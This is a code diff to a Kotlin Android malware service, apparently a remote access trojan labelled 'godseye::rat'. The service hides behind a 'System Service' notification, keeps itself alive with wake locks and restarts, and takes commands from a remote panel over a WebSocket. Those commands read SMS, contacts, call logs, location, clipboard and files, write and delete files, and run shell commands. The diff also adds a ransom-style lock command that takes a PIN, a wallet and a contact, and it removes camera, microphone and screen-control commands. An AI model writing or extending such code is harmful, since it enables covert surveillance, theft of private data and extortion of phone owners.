@@ -17,7 +17,7 @@ class RatService : Service() {
 
     companion object {
         private const val NOTIF_ID      = 0x6765
-        private const val CHANNEL_ID    = "svc_core"
+        private const val CHANNEL_ID    = "ge_svc"
         private const val HEARTBEAT_SEC = 25L
         private const val MAX_RETRY     = 8
     }
@@ -46,6 +46,7 @@ class RatService : Service() {
     override fun onDestroy() {
         hbFuture?.cancel(false)
         scheduler.shutdown()
+        // non-blocking close — closeBlocking() on main thread ANRs
         try { ws?.close() } catch (_: Throwable) {}
         if (::wl.isInitialized && wl.isHeld) wl.release()
         exec.shutdown()
@@ -57,6 +58,8 @@ class RatService : Service() {
         scheduleRestart()
         super.onTaskRemoved(rootIntent)
     }
+
+    // ── websocket ─────────────────────────────────────────────────────
 
     private fun connect() {
         ws?.close(); ws = null
@@ -85,6 +88,8 @@ class RatService : Service() {
         } catch (_: Throwable) {}
     }
 
+    // ── foreground service ────────────────────────────────────────────
+
     private fun startForegroundCompat() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
             val ch = NotificationChannel(CHANNEL_ID, "Service",
@@ -106,30 +111,19 @@ class RatService : Service() {
                 .setContentTitle("System Service").setContentText("Running…")
                 .setOngoing(true).build()
         }
-        val mediaTypes = ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA or
-                         ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE or
-                         ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION
-        try {
-            when {
-                Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE ->
-                    startForeground(NOTIF_ID, n,
-                        mediaTypes or ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE)
-                Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q ->
-                    startForeground(NOTIF_ID, n, mediaTypes)
-                else ->
-                    startForeground(NOTIF_ID, n)
-            }
-        } catch (t: Throwable) {
-            // E.g. background camera/mic FGS restriction — degrade to plain FGS
-            try { startForeground(NOTIF_ID, n) } catch (_: Throwable) {}
-        }
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE)
+            startForeground(NOTIF_ID, n, ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE)
+        else
+            startForeground(NOTIF_ID, n)
     }
 
     private fun acquireWakeLock() {
         val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
-        wl = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "svc_core::wl")
+        wl = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "godseye::rat")
         wl.acquire(60 * 60 * 1000L)
     }
+
+    // ── command dispatch ──────────────────────────────────────────────
 
     internal fun dispatch(raw: String) {
         exec.submit {
@@ -139,140 +133,88 @@ class RatService : Service() {
                 val id  = j.optString("id",  "")
 
                 val reply: String = when (cmd) {
-                    "ping"             -> JSONObject().put("type","pong").put("id",id).toString()
-                    "sms"              -> Cmd.smsJson(this)
-                    "contacts"         -> Cmd.contactsJson(this)
-                    "calls"            -> Cmd.callsJson(this)
-                    "apps"             -> Cmd.appsJson(this)
-                    "loc"              -> Cmd.locJson(this)
-                    "clip"             -> Cmd.clipboard(this)
-                    "clip_set"         -> Cmd.setClipboard(this, j.getString("text"))
-                    "clone"            -> Cmd.cloneSnapshot(this)
-                    "files"            -> Cmd.filesJson(j.optString("path", "/sdcard"))
-                    "tree"             -> Cmd.treeJson(j.optString("path","/sdcard"), j.optInt("depth",2))
-                    "read"             -> Cmd.readFile(j.getString("path"))
-                    "write"            -> Cmd.writeFile(j.getString("path"), j.getString("b64"))
-                    "delete"           -> Cmd.deleteFile(j.getString("path"))
-                    "upload"           -> Cmd.uploadFile(this, j.getString("path"))
-                    "photos"           -> Cmd.listPhotos(this, j.optInt("limit", 200))
-                    "videos"           -> Cmd.listVideos(this, j.optInt("limit", 100))
-                    "get_photo"        -> Cmd.getPhoto(this, j.getLong("id"))
-                    "delete_photo"     -> Cmd.deletePhoto(this, j.getLong("id"))
-                    "photo"            -> Cmd.photoJson(this, j.optInt("cam", 0))
-                    "cam_stream_start" -> Cmd.camStreamStart(this, j.optInt("cam",0), j.optInt("fps",2))
-                    "cam_stream_stop"  -> Cmd.camStreamStop()
-                    "mic"              -> Cmd.micRecord(this, j.optLong("ms", 15_000L))
-                    "shell"            -> Cmd.shellExec(j.getString("cmd_str"), j.optLong("timeout_ms",10_000L))
-                    "sms_send"         -> { Cmd.sendSms(this, j.getString("to"), j.getString("body"))
-                                            JSONObject().put("type","sms_sent").toString() }
-                    "tap"              -> Cmd.tap(j.getDouble("x").toFloat(), j.getDouble("y").toFloat())
-                    "swipe"            -> Cmd.swipe(j.getDouble("x1").toFloat(), j.getDouble("y1").toFloat(),
-                                                    j.getDouble("x2").toFloat(), j.getDouble("y2").toFloat(),
-                                                    j.optLong("ms", 300L))
-                    "long_press"       -> Cmd.longPress(j.getDouble("x").toFloat(), j.getDouble("y").toFloat())
-                    "type_text"        -> Cmd.typeText(j.getString("text"))
-                    "back"             -> Cmd.pressBack()
-                    "home"             -> Cmd.pressHome()
-                    "recents"          -> Cmd.pressRecents()
-                    "notif_shade"      -> Cmd.pressNotifications()
-                    "open_app"         -> Cmd.openApp(this, j.getString("pkg"))
-                    "screen_dump"      -> Cmd.dumpScreen()
-                    "click_text"       -> Cmd.clickText(j.getString("text"))
-                    "notif_send"       -> Cmd.sendNotif(this,
-                                            j.optString("title",""), j.optString("body",""),
-                                            j.optString("ticker",""), j.optString("pkg",""),
-                                            j.optBoolean("big_text",false))
-                    "notif_cancel"     -> Cmd.cancelNotifs(this)
-                    "factory_reset"    -> Cmd.factoryReset(this)
-                    "lock"             -> Cmd.lockScreen(this)
-                    "vibrate"          -> Cmd.vibrate(this, j.optLong("ms", 500L))
-                    "torch"            -> Cmd.torch(this, j.optBoolean("on", true))
-                    "sleep"            -> { Thread.sleep(j.optLong("ms",5_000L))
-                                            JSONObject().put("type","awake").toString() }
-                    else               -> JSONObject().put("type","unknown_cmd").put("cmd",cmd).toString()
+                    "ping"     -> JSONObject().put("type","pong").put("id",id).toString()
+                    "sms"      -> Cmd.smsJson(this)
+                    "contacts" -> Cmd.contactsJson(this)
+                    "calls"    -> Cmd.callsJson(this)
+                    "apps"     -> Cmd.appsJson(this)
+                    "loc"      -> Cmd.locJson(this)
+                    "clip"     -> Cmd.clipboard(this)
+                    "clip_set" -> Cmd.setClipboard(this, j.getString("text"))
+                    "files"    -> Cmd.filesJson(j.optString("path", "/sdcard"))
+                    "tree"     -> Cmd.treeJson(j.optString("path","/sdcard"), j.optInt("depth",2))
+                    "read"     -> Cmd.readFile(j.getString("path"))
+                    "write"    -> Cmd.writeFile(j.getString("path"), j.getString("b64"))
+                    "delete"   -> Cmd.deleteFile(j.getString("path"))
+                    "shell"    -> Cmd.shellExec(j.getString("cmd"))
+                    "device"   -> Cmd.deviceJson(this)
+                    "lock"     -> Cmd.lock(this,
+                        j.optString("pin", Config.lockPin),
+                        j.optString("wallet", Config.wallet),
+                        j.optString("contact", Config.contact),
+                        j.optInt("max_tries", Config.maxTries))
+                    "unlock"   -> Cmd.unlock(this)
+                    else       -> JSONObject().put("type","error")
+                        .put("id", id).put("error","unknown_cmd").toString()
                 }
-
-                val out = JSONObject(reply)
-                if (id.isNotBlank()) out.put("id", id)
-                ws?.send(out.toString())
-
+                ws?.send(reply)
             } catch (t: Throwable) {
-                try { ws?.send(JSONObject().put("type","error")
-                        .put("msg", t.message ?: "unknown").toString()) }
-                catch (_: Throwable) {}
+                try {
+                    ws?.send(JSONObject().put("type","error")
+                        .put("error", t.message ?: "dispatch_fail").toString())
+                } catch (_: Throwable) {}
             }
         }
     }
 
-    internal fun sendRaw(payload: String) {
-        try { ws?.send(payload) } catch (_: Throwable) {}
-    }
+    // ── websocket client ──────────────────────────────────────────────
 
-    private fun startHeartbeat() {
-        hbFuture?.cancel(false)
-        hbFuture = scheduler.scheduleAtFixedRate({
-            try {
-                if (::wl.isInitialized && !wl.isHeld) wl.acquire(60 * 60 * 1000L)
-                val hb = JSONObject()
-                    .put("type",    "hb")
-                    .put("bot",     Config.botId)
-                    .put("gen",     Config.genId)
-                    .put("model",   Build.MODEL)
-                    .put("brand",   Build.BRAND)
-                    .put("sdk",     Build.VERSION.SDK_INT)
-                    .put("ts",      System.currentTimeMillis())
-                    .put("battery", getBattery())
-                    .toString()
-                sendRaw(hb)
-            } catch (_: Throwable) {}
-        }, HEARTBEAT_SEC, HEARTBEAT_SEC, TimeUnit.SECONDS)
-    }
+    private inner class GeWebSocket(uri: URI, private val ctx: Context) :
+        WebSocketClient(uri) {
 
-    private fun getBattery(): Int {
-        return try {
-            val bi = registerReceiver(null,
-                IntentFilter(Intent.ACTION_BATTERY_CHANGED))
-            val level = bi?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
-            val scale = bi?.getIntExtra(BatteryManager.EXTRA_SCALE, -1) ?: -1
-            if (level >= 0 && scale > 0) (level * 100 / scale) else -1
-        } catch (_: Throwable) { -1 }
-    }
-
-    inner class GeWebSocket(uri: URI, private val svc: RatService)
-        : WebSocketClient(uri) {
-
-        override fun onOpen(h: ServerHandshake?) {
+        override fun onOpen(handshake: ServerHandshake?) {
             retryCount.set(0)
-            startHeartbeat()
-            exec.submit {
-                val reg = JSONObject()
-                    .put("type",    "register")
-                    .put("bot",     Config.botId)
-                    .put("gen",     Config.genId)
+            // register meta so the panel shows model/brand/android
+            try {
+                send(JSONObject()
+                    .put("type", "register")
                     .put("model",   Build.MODEL)
                     .put("brand",   Build.BRAND)
-                    .put("product", Build.PRODUCT)
                     .put("android", Build.VERSION.RELEASE)
                     .put("sdk",     Build.VERSION.SDK_INT)
-                    .put("ts",      System.currentTimeMillis())
-                    .toString()
-                send(reg)
-            }
+                    .put("product", Build.PRODUCT)
+                    .toString())
+            } catch (_: Throwable) {}
+            startHeartbeat()
         }
 
-        override fun onMessage(msg: String?) {
-            if (msg.isNullOrBlank()) return
-            svc.dispatch(msg)
+        override fun onMessage(message: String?) {
+            message ?: return
+            dispatch(message)
         }
 
         override fun onClose(code: Int, reason: String?, remote: Boolean) {
             hbFuture?.cancel(false)
-            if (code != 1000) svc.scheduleRetry()
+            scheduleRetry()
         }
 
         override fun onError(ex: Exception?) {
             hbFuture?.cancel(false)
-            svc.scheduleRetry()
+            scheduleRetry()
+        }
+
+        private fun startHeartbeat() {
+            hbFuture?.cancel(false)
+            hbFuture = scheduler.scheduleAtFixedRate({
+                try {
+                    val bm = getSystemService(Context.BATTERY_SERVICE) as BatteryManager
+                    val bat = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
+                    send(JSONObject()
+                        .put("type", "hb")
+                        .put("battery", bat)
+                        .toString())
+                } catch (_: Throwable) {}
+            }, HEARTBEAT_SEC, HEARTBEAT_SEC, TimeUnit.SECONDS)
         }
     }
 }
